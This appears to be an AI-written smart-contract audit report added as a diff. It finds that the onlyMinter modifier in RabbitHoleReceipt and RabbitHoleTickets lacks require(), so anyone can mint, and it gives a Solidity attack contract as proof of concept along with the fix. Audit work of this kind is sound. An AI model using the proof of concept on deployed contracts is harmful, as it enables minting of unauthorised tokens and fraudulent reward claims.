@@ -1,0 +1,98 @@
+Based on my analysis of the provided smart contracts, I've identified critical access control vulnerabilities in both files.
+
+## Vulnerability Analysis
+
+### 1. RabbitHoleReceipt.sol - Broken `onlyMinter` Modifier
+
+**Function:** `onlyMinter` modifier (lines ~680-683) and `mint` function (lines ~706-712)
+
+**Issue:** The `onlyMinter` modifier is broken because it uses a comparison expression without `require()`:
+
+```solidity
+modifier onlyMinter() {
+    msg.sender == minterAddress;  // This just evaluates and discards the result!
+    _;
+}
+```
+
+The expression `msg.sender == minterAddress;` is a statement that evaluates the comparison but does nothing with the result. It should be `require(msg.sender == minterAddress);` to actually enforce the access control.
+
+**Impact:** Anyone can call `mint()` to mint receipt NFTs, which are used to claim quest rewards. This allows attackers to create fraudulent receipts and claim rewards they're not entitled to.
+
+### 2. RabbitHoleTickets.sol - Broken `onlyMinter` Modifier
+
+**Function:** `onlyMinter` modifier (lines ~965-968), `mint` function (lines ~991-994), and `mintBatch` function (lines ~1001-1008)
+
+**Issue:** Same broken modifier pattern:
+
+```solidity
+modifier onlyMinter() {
+    msg.sender == minterAddress;  // This just evaluates and discards the result!
+    _;
+}
+```
+
+**Impact:** Anyone can call `mint()` and `mintBatch()` to mint arbitrary ERC-1155 tickets/tokens in any quantity.
+
+## Proof of Concept
+
+```javascript
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.15;
+
+// Attack contract demonstrating the broken onlyMinter modifier
+contract AttackPoC {
+    RabbitHoleReceipt public receipt;
+    RabbitHoleTickets public tickets;
+    
+    constructor(address _receipt, address _tickets) {
+        receipt = RabbitHoleReceipt(_receipt);
+        tickets = RabbitHoleTickets(_tickets);
+    }
+    
+    // Anyone can mint receipts - no access control enforced
+    function attackMintReceipt(address to, string memory questId) external {
+        receipt.mint(to, questId);
+    }
+    
+    // Anyone can mint tickets - no access control enforced
+    function attackMintTicket(address to, uint256 id, uint256 amount, bytes memory data) external {
+        tickets.mint(to, id, amount, data);
+    }
+    
+    // Anyone can batch mint tickets - no access control enforced
+    function attackMintBatchTickets(
+        address to,
+        uint256[] memory ids,
+        uint256[] memory amounts,
+        bytes memory data
+    ) external {
+        tickets.mintBatch(to, ids, amounts, data);
+    }
+}
+```
+
+## Summary
+
+| Contract | Function/Modifier | Line | Issue |
+|----------|-------------------|------|-------|
+| RabbitHoleReceipt.sol | `onlyMinter` | ~680-683 | Modifier missing `require()`, allowing anyone to bypass minter check |
+| RabbitHoleReceipt.sol | `mint` | ~706-712 | Uses broken `onlyMinter`, allowing unauthorized minting of receipt NFTs |
+| RabbitHoleTickets.sol | `onlyMinter` | ~965-968 | Modifier missing `require()`, allowing anyone to bypass minter check |
+| RabbitHoleTickets.sol | `mint` | ~991-994 | Uses broken `onlyMinter`, allowing unauthorized minting of tickets |
+| RabbitHoleTickets.sol | `mintBatch` | ~1001-1008 | Uses broken `onlyMinter`, allowing unauthorized batch minting of tickets |
+
+**Fix:** Change the modifier in both contracts from:
+```solidity
+modifier onlyMinter() {
+    msg.sender == minterAddress;
+    _;
+}
+```
+to:
+```solidity
+modifier onlyMinter() {
+    require(msg.sender == minterAddress, "Not minter");
+    _;
+}
+```
